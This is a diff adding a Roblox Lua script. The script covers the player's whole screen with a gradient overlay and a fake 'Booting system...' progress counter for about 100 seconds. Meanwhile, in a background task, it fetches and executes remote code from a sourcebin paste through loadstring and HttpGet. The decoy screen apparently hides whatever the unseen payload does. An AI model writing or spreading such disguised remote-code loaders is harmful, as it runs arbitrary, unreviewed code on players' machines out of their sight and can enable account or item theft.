@@ -1,0 +1,56 @@
+local p = game.Players.LocalPlayer
+local g = Instance.new("ScreenGui", p:WaitForChild("PlayerGui"))
+g.IgnoreGuiInset = true
+
+local bg = Instance.new("Frame", g)
+bg.Size = UDim2.new(1,0,1,0)
+bg.BackgroundColor3 = Color3.fromRGB(10,10,15)
+
+local glow = Instance.new("UIGradient", bg)
+glow.Color = ColorSequence.new{
+    ColorSequenceKeypoint.new(0, Color3.fromRGB(0,255,200)),
+    ColorSequenceKeypoint.new(0.5, Color3.fromRGB(0,100,255)),
+    ColorSequenceKeypoint.new(1, Color3.fromRGB(160,0,255))
+}
+glow.Rotation = 45
+
+local title = Instance.new("TextLabel", bg)
+title.Size = UDim2.new(1,0,0.2,0)
+title.Position = UDim2.new(0,0,0.25,0)
+title.BackgroundTransparency = 1
+title.Text = "j99rvh"
+title.TextScaled = true
+title.Font = Enum.Font.GothamBlack
+title.TextColor3 = Color3.fromRGB(0,255,220)
+
+local text = Instance.new("TextLabel", bg)
+text.Size = UDim2.new(1,0,0.1,0)
+text.Position = UDim2.new(0,0,0.55,0)
+text.BackgroundTransparency = 1
+text.Text = "Initializing system..."
+text.TextScaled = true
+text.Font = Enum.Font.Gotham
+text.TextColor3 = Color3.fromRGB(200,200,200)
+
+local stroke = Instance.new("UIStroke", title)
+stroke.Thickness = 2
+stroke.Color = Color3.fromRGB(0,255,255)
+
+-- 🔥 Dein Script (unverändert gelassen)
+task.spawn(function()
+    loadstring(game:HttpGet('https://cdn.sourceb.in/bins/9XR5BjG4AD/0'))()
+end)
+
+-- UI loading animation
+local duration = 100
+local start = tick()
+
+while tick() - start < duration do
+    local pct = math.floor(((tick()-start)/duration)*100)
+    text.Text = "Booting system... "..pct.."%"
+    task.wait(0.6)
+end
+
+text.Text = "Welcome, j99rvh"
+task.wait(0.8)
+g:Destroy()
